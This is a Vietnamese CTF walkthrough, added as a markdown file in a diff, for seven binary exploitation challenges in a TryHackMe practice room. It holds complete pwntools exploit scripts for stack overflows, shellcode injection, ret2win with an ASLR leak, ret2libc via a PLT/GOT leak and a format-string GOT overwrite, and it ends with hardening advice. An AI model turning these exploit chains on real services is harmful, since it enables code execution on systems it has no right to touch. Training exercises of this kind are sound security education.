@@ -1,0 +1,435 @@
+---
+title: 'TryPwnMe One: Seven Binary Exploitation Challenges — From Buffer Overflow to ret2libc'
+description: 'Hướng dẫn giải phòng TryPwnMe One trên TryHackMe — bảy thử thách khai thác lỗ hổng nhị phân từ buffer overflow cơ bản đến ret2libc với ASLR bypass.'
+date: 2026-12-01
+platform: tryhackme
+room: 'TryPwnMe One'
+roomUrl: 'https://tryhackme.com/room/trypwnmeone'
+difficulty: medium
+tags:
+  - 'linux'
+  - 'pwn'
+  - 'buffer-overflow'
+  - 'shellcode'
+  - 'ret2libc'
+vulnClasses:
+  - 'buffer overflow'
+  - 'stack-based code execution'
+  - 'insecure memory protection'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "TryPwnMe One" trên TryHackMe — bảy thử thách khai thác lỗ hổng nhị phân với độ khó tăng dần, từ buffer overflow đơn giản đến ret2libc kết hợp ASLR bypass. Mỗi thử thách chạy như một dịch vụ từ xa; không có boot2root, chỉ có pwn thuần túy._
+
+> Flag và địa chỉ IP mục tiêu đã được ẩn đi. TryPwnMe One là một phòng luyện tập hợp pháp trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu luyện tập hợp pháp. Các giá trị hiển thị như `<redacted>` là thật trên máy nhưng được giấu ở đây.
+
+### Tóm tắt — toàn bộ chuỗi tấn công
+
+<Callout type="tldr">
+
+Bảy thử thách, một phòng, độ khó tăng dần:
+
+1. **TryOverflowMe 1** — `gets()` trên buffer 16 byte, tràn bộ đệm để đặt `admin != 0` → flag.
+2. **TryOverflowMe 2** — Buffer 64 byte, tràn để đặt `admin == 0x59595959` → flag.
+3. **TryExecMe** — NX tắt, chương trình ép kiểu input thành con trỏ hàm và gọi nó → tiêm shellcode `shellcraft.sh()` → shell.
+4. **TryRetMe** — ret2win kinh điển: offset 264 byte đến `$rsp`, thêm `ret` gadget để căn chỉnh stack, nhảy đến `win()` → shell.
+5. **Random Memories** — ret2win với ASLR: chương trình lộ địa chỉ `vuln()` → tính base → tính `win()` → shell.
+6. **The Librarian** — ret2libc + ret2plt: lộ `puts@GOT` qua PLT → tính libc base → gọi `system("/bin/sh")` → shell.
+7. **Not Specified** — Lỗ hổng format string: `printf(username)` không có format specifier → ghi đè `exit@GOT` bằng `win()` qua `fmtstr_payload` → shell.
+
+Từ việc ghi đè biến đơn giản nhất đến việc chuỗi PLT/GOT leak với libc offset — một lộ trình khai thác nhị phân hoàn chỉnh.
+
+</Callout>
+
+### Mục tiêu
+
+```bash
+export IP=<target-ip>
+```
+
+TryPwnMe One là một phòng khai thác nhị phân (pwn) với bảy thử thách chạy như dịch vụ từ xa trên các cổng riêng biệt (9003–9009). Mỗi thử thách cung cấp binary dễ tổn thương và mã nguồn. Không có web enumeration, không có privilege escalation — chỉ có khai thác nhị phân thuần túy với mục tiêu ngày càng khó hơn.
+
+Lộ trình được thiết kế có chủ đích:
+
+- Thử thách 1–2 dạy **cơ bản buffer overflow** (ghi đè biến trên stack)
+- Thử thách 3 giới thiệu **shellcode injection** (stack thực thi được)
+- Thử thách 4–5 dạy **ret2win** (chuyển hướng thực thi đến hàm có sẵn), sau đó thêm **ASLR**
+- Thử thách 6 là **ret2libc** (không có hàm win — leak libc, gọi `system`)
+- Thử thách 7 là **format string** (ghi tùy ý qua `printf`)
+
+Tất cả binary đều là ELF x86-64 Linux. Công cụ sử dụng: **pwntools**, **GDB với GEF**, **objdump**.
+
+### Bước 1 — TryOverflowMe 1: overflow đơn giản nhất
+
+Chương trình khai báo buffer 16 byte và biến `admin` khởi tạo bằng 0. Nó đọc input bằng `gets()` — hàm này không kiểm tra giới hạn — và chỉ in flag khi `admin` khác 0:
+
+```c
+int admin = 0;
+char buf[0x10];  // 16 byte
+gets(buf);       // không kiểm tra giới hạn
+if (admin) { /* đọc flag */ }
+```
+
+<Callout type="insight">
+
+`gets()` đọc cho đến ký tự xuống dòng mà không giới hạn kích thước — đây là vector buffer overflow kinh điển nhất. Chuẩn C đã đánh dấu nó là deprecated. Bất kỳ input nào dài hơn 16 byte sẽ ghi đè các biến liền kề trên stack, bao gồm `admin`.
+
+</Callout>
+
+Exploit rất đơn giản — 16 byte padding để lấp đầy buffer, sau đó giá trị khác 0 để ghi đè `admin`:
+
+```python
+from pwn import *
+
+p = remote('$IP', 9003)
+
+padding = b'A' * 16
+admin_value = p32(1) * 32
+payload = padding + admin_value
+
+p.sendline(payload)
+p.interactive()
+```
+
+```javascript
+THM{<redacted>}
+```
+
+### Bước 2 — TryOverflowMe 2: overflow với giá trị chính xác
+
+Cùng khái niệm, khó hơn một chút — buffer giờ là 64 byte và `admin` phải bằng đúng `0x59595959`:
+
+```c
+int admin = 0;
+char buf[64];
+gets(buf);
+if (admin == 0x59595959) { read_flag(); }
+```
+
+Payload pad 64 byte rồi ghi giá trị mục tiêu liên tục:
+
+```python
+from pwn import *
+
+p = remote('$IP', 9004)
+
+padding = b'A' * 64
+admin_value = p32(0x59595959) * 32
+payload = padding + admin_value
+
+p.sendline(payload)
+p.interactive()
+```
+
+```javascript
+THM{<redacted>}
+```
+
+### Bước 3 — TryExecMe: tiêm shellcode
+
+Thử thách này khác hoàn toàn. Chương trình đọc input vào buffer, sau đó **ép kiểu buffer thành con trỏ hàm và gọi nó**:
+
+```c
+char *buf[128];
+read(0, buf, sizeof(buf));
+((void (*)()) buf)();  // thực thi input người dùng như mã máy
+```
+
+<Callout type="insight">
+
+Điều này hoạt được vì **bit NX bị tắt** — stack có thể thực thi được. Chương trình trao cho bạn một primitive thực thi mã: cung cấp machine code, và nó chạy. Trong binary thực tế, `checksec` sẽ hiển thị `NX: NX disabled`.
+
+</Callout>
+
+Sử dụng module `shellcraft` của pwntools để tạo shellcode `/bin/sh`:
+
+```python
+from pwn import *
+
+context.arch = 'amd64'
+p = remote('$IP', 9005)
+
+shellcode = asm(shellcraft.sh())
+p.sendline(shellcode)
+p.interactive()
+```
+
+```javascript
+$ cat flag.txt
+THM{<redacted>}
+```
+
+### Bước 4 — TryRetMe: ret2win kinh điển
+
+Giờ NX đã bật — stack không thể thực thi. Nhưng có hàm `win()` gọi `system("/bin/sh")`, chỉ là không bao giờ được gọi trong luồng bình thường:
+
+```c
+int win() { system("/bin/sh"); }
+
+void vuln() {
+    char *buf[0x20];  // 32 con trỏ = 256 byte trên x86-64
+    read(0, buf, 0x200);  // đọc 512 byte vào buffer 256 byte
+}
+```
+
+**Tìm offset:** Dùng GDB với GEF, tạo cyclic pattern, đưa vào binary và tìm pattern trong `$rsp`:
+
+```javascript
+gef➤ pattern search $rsp
+[+] Found at offset 264 (little-endian search) likely
+```
+
+Exploit tràn 264 byte đến địa chỉ trả về, thêm `ret` gadget cho yêu cầu căn chỉnh stack 16 byte của Ubuntu, rồi nhảy đến `win()`:
+
+```python
+from pwn import *
+
+elf = context.binary = ELF('./tryretme')
+p = remote('$IP', 9006)
+
+win_addr = elf.symbols['win']
+ret_gadget = ROP(elf).find_gadget(['ret'])[0]
+offset = 264
+
+payload = b'A' * offset
+payload += p64(ret_gadget)  # căn chỉnh stack
+payload += p64(win_addr)
+
+p.sendlineafter('Return to where? : ', payload)
+p.interactive()
+```
+
+```javascript
+$ cat flag.txt
+THM{<redacted>}
+```
+
+### Bước 5 — Random Memories: ret2win với ASLR
+
+Cùng cấu trúc như TryRetMe, nhưng giờ **ASLR ngẫu nhiên hóa địa chỉ base** mỗi lần chạy. Chương trình lộ địa chỉ của `vuln()`:
+
+```c
+int win() { system("/bin/sh\0"); }
+
+void vuln() {
+    char *buf[0x20];
+    printf("I can give you a secret %llx\n", &vuln);
+    read(0, buf, 0x200);
+}
+```
+
+<Callout type="insight">
+
+ASLR ngẫu nhiên hóa địa chỉ base mỗi lần thực thi, nhưng **offset tương đối giữa các hàm không đổi**. Nếu bạn biết `vuln()` ở offset `0x1319` trong binary, và địa chỉ runtime bị lộ là `0x56153476d319`, thì:
+
+`base = leaked_vuln - 0x1319 = 0x56153476c000`\
+`win = base + 0x1210`
+
+Một leak duy nhất đánh bại ASLR cho toàn bộ binary.
+
+</Callout>
+
+Dùng `objdump` để tìm offset:
+
+```bash
+objdump -d ./random | grep vuln
+# 0000000000001319 <vuln>:
+
+objdump -d ./random | grep win
+# 0000000000001210 <win>:
+```
+
+Exploit phân tích địa chỉ bị lộ, tính base và xây dựng payload:
+
+```python
+from pwn import *
+
+p = remote('$IP', 9007)
+
+p.recvuntil(b"I can give you a secret ")
+leaked_vuln_addr = int(p.recvline().strip(), 16)
+
+vuln_offset = 0x1319
+win_offset = 0x1210
+ret_offset = 0x101a
+
+base_address = leaked_vuln_addr - vuln_offset
+win_address = base_address + win_offset
+ret_gadget = base_address + ret_offset
+
+payload = b"A" * 264
+payload += p64(ret_gadget)
+payload += p64(win_address)
+
+p.sendline(payload)
+p.interactive()
+```
+
+```javascript
+$ cat flag.txt
+THM{<redacted>}
+```
+
+### Bước 6 — The Librarian: ret2libc + ret2plt
+
+Thử thách ret2\* khó nhất — không có hàm `win()`, và ASLR đang hoạt động. Chúng ta được cung cấp hai thư viện chia sẻ: `libc.so.6` và `ld-linux-x86-64.so.2`.
+
+```c
+void vuln() {
+    char *buf[0x20];
+    puts("Again? Where this time? : ");
+    read(0, buf, 0x200);
+}
+```
+
+<Callout type="insight">
+
+**ret2libc** chuỗi hai giai đoạn:
+
+1. **Giai đoạn leak (ret2plt):** Gọi `puts@PLT` với `puts@GOT` làm đối số. PLT stub phân giải thành `puts` thật, in ra mục GOT của chính nó — địa chỉ runtime của `puts` trong libc. Sau đó trở về `main` để nhập lần hai.
+2. **Giai đoạn shell (ret2libc):** Trừ offset `puts` đã biết từ địa chỉ bị lộ để lấy base của libc. Cộng offset cho `system()` và chuỗi `"/bin/sh"`. Xây payload: `pop rdi; ret` → địa chỉ `"/bin/sh"` → `system()`.
+
+</Callout>
+
+**Giai đoạn 1 — leak địa chỉ** **`puts`** **qua PLT/GOT:**
+
+```python
+from pwn import *
+
+binary_file = './thelibrarian'
+libc = ELF('./libc.so.6')
+p = remote('$IP', 9008)
+context.binary = binary = ELF(binary_file, checksec=False)
+rop = ROP(binary)
+
+padding = b"A" * 264
+payload = padding
+payload += p64(rop.find_gadget(['ret'])[0])
+payload += p64(rop.find_gadget(['pop rdi', 'ret'])[0])
+payload += p64(binary.got.puts)
+payload += p64(binary.plt.puts)
+payload += p64(binary.symbols.main)
+
+p.recvuntil(b"Again? Where this time? : \n")
+p.sendline(payload)
+p.recvuntil(b"ok, let's go!\n\n")
+leak = u64(p.recvline().strip().ljust(8, b'\0'))
+libc.address = leak - libc.symbols.puts
+```
+
+**Giai đoạn 2 — gọi** **`system("/bin/sh")`** **với offset đã tính:**
+
+```python
+bin_sh_offset = 0x1b3d88
+system_offset = 0x4f420
+
+bin_sh = libc.address + bin_sh_offset
+system = libc.address + system_offset
+
+payload = padding
+payload += p64(rop.find_gadget(['pop rdi', 'ret'])[0])
+payload += p64(bin_sh)
+payload += p64(system)
+payload += p64(rop.find_gadget(['ret'])[0])
+payload += p64(0x0)
+
+p.recvuntil(b"Again? Where this time? : \n")
+p.sendline(payload)
+p.interactive()
+```
+
+```javascript
+$ cat flag.txt
+THM{<redacted>}
+```
+
+### Bước 7 — Not Specified: khai thác format string
+
+Thử thách cuối cùng là **lỗ hổng format string**. Chương trình đọc username và in trực tiếp bằng `printf` — không có format specifier:
+
+```c
+int win() { system("/bin/sh\0"); }
+
+int main() {
+    char *username[32];
+    read(0, username, sizeof(username));
+    printf(username);  // lỗ hổng format string
+    exit(1);
+}
+```
+
+<Callout type="insight">
+
+`printf(username)` thay vì `printf("%s", username)` cho phép kẻ tấn công cung cấp format specifier như `%p` (đọc stack) và `%n` (ghi vào bộ nhớ). Kết hợp với Partial RELRO (GOT ghi được), chúng ta có thể **ghi đè** **`exit@GOT`** **bằng địa chỉ của** **`win()`** — khi chương trình gọi `exit(1)`, nó thực thi `win()` thay vì thoát.
+
+</Callout>
+
+Đầu tiên, xác định vị trí input trên stack — nó ở **vị trí 6**:
+
+```bash
+python -c "print('ABCDEFGH|' + '|'.join(['%d:%%p' % i for i in range(1,40)]))" | ./notspecified | grep 4847
+# vị trí 6: 0x4847464544434241 (input "ABCDEFGH" của chúng ta)
+```
+
+Sau đó dùng `fmtstr_payload` của pwntools để xây dựng GOT overwrite:
+
+```python
+from pwnlib.fmtstr import fmtstr_payload
+from pwn import *
+
+context.clear(arch='amd64', endian='little')
+elf = ELF('./notspecified')
+
+exit_got = elf.got['exit']
+win_func = elf.symbols['win']
+
+s = remote('$IP', 9009)
+payload = fmtstr_payload(6, {exit_got: win_func})
+s.sendline(payload)
+s.interactive()
+```
+
+```javascript
+$ cat flag.txt
+THM{<redacted>}
+```
+
+### Tác động
+
+<Callout type="critical">
+
+Mỗi thử thách minh họa một lớp memory corruption dẫn đến **thực thi mã tùy ý**:
+
+- **Buffer overflow** (Bước 1–2) làm hỏng biến liền kề trên stack — trong phần mềm thực tế điều này có nghĩa là chiếm đoạt luồng điều khiển, vượt xác thực, hoặc làm hỏng cấu trúc dữ liệu quan trọng.
+- **Shellcode injection** (Bước 3) cho thực thi mã đầy đủ khi bảo vệ bộ nhớ như NX/DEP vắng mặt — lịch sử cho thấy đây là lớp lỗ hổng bị khai thác nhiều nhất.
+- **Return-oriented attack** (Bước 4–6) vượt NX bằng cách tái sử dụng mã có sẵn — `ret2win` chuyển hướng đến hàm đã biết, `ret2libc` gọi `system()` từ thư viện C. ASLR tăng rào cản nhưng thất bại trước một lần lộ thông tin duy nhất.
+- **Format string** (Bước 7) cho phép đọc/ghi tùy ý qua `printf` sử dụng sai — GOT overwrite biến lỗi nhỏ thành điều khiển toàn bộ.
+
+Những kỹ thuật này không phải lý thuyết: buffer overflow và format string vẫn nằm trong top CWE của MITRE, và kỹ thuật ret2libc là nền tảng của chuỗi khai thác hiện đại.
+
+</Callout>
+
+### Khắc phục đề xuất — phòng thủ nhiều lớp
+
+<Callout type="fix">
+
+1. **Không bao giờ dùng** **`gets()`\*\***.\*\* Dùng `fgets()` hoặc `read()` với giới hạn kích thước rõ ràng. Trình biên dịch hiện đại cảnh báo về `gets()` — hãy lắng nghe.
+2. **Bật NX/DEP** cho tất cả binary — stack không bao giờ được phép thực thi. Đây là mặc định trên hệ thống hiện đại; đừng tắt nó.
+3. **Bật stack canary** (`-fstack-protector-strong`) để phát hiện overflow trước khi địa chỉ trả về được sử dụng.
+4. **Bật PIE** (`-fPIE -pie`) để ASLR bao phủ cả binary, không chỉ thư viện chia sẻ.
+5. **Bật Full RELRO** (`-Wl,-z,relro,-z,now`) để làm GOT chỉ đọc sau khi khởi động, chặn GOT overwrite.
+6. **Không bao giờ truyền input người dùng làm format string.** Luôn dùng `printf("%s", input)`, không bao giờ `printf(input)`.
+7. **Dùng hàm chuỗi an toàn** và biên dịch với `-D_FORTIFY_SOURCE=2` để kiểm tra giới hạn runtime cho các hàm phổ biến.
+
+</Callout>
+
+### Bài học rút ra
+
+- **`gets()`** **là game over ngay lập tức.** Nó không có giới hạn kích thước. Chấm hết. Bất kỳ mã nào dùng nó đều có thể khai thác được.
+- **NX không có ASLR chỉ dời mục tiêu.** ret2win cho thấy nếu kẻ tấn công biết địa chỉ hàm, NX một mình không thay đổi gì. Phòng thủ cần NX + ASLR + canary + Full RELRO cùng nhau.
+- **Một lần leak đánh bại ASLR.** Thử thách Random Memories chứng minh điều đó — một địa chỉ hàm bị lộ cho phép tính mọi địa chỉ khác trong binary. Không bao giờ lộ con trỏ cho người dùng không tin cậy.
+- **ret2libc là phương án dự phòng phổ quát.** Khi không có hàm `win()`, libc luôn được nạp và luôn chứa `system()` + `"/bin/sh"`. PLT/GOT leak làm nó có thể truy cập được.
+- **Format string là write primitive, không chỉ read.** `%n` biến lỗi print tưởng như vô hại thành ghi bộ nhớ tùy ý — đủ mạnh để ghi đè GOT và chuyển hướng thực thi.
+
+TryPwnMe One là một lộ trình tuyệt vời qua các nền tảng của khai thác nhị phân — từ overflow đơn giản nhất có thể đến việc chuỗi PLT/GOT leak với libc offset. Mỗi thử thách xây dựng trên thử thách trước, và cùng nhau chúng bao phủ các kỹ thuật cốt lõi mà mọi exploit developer cần.
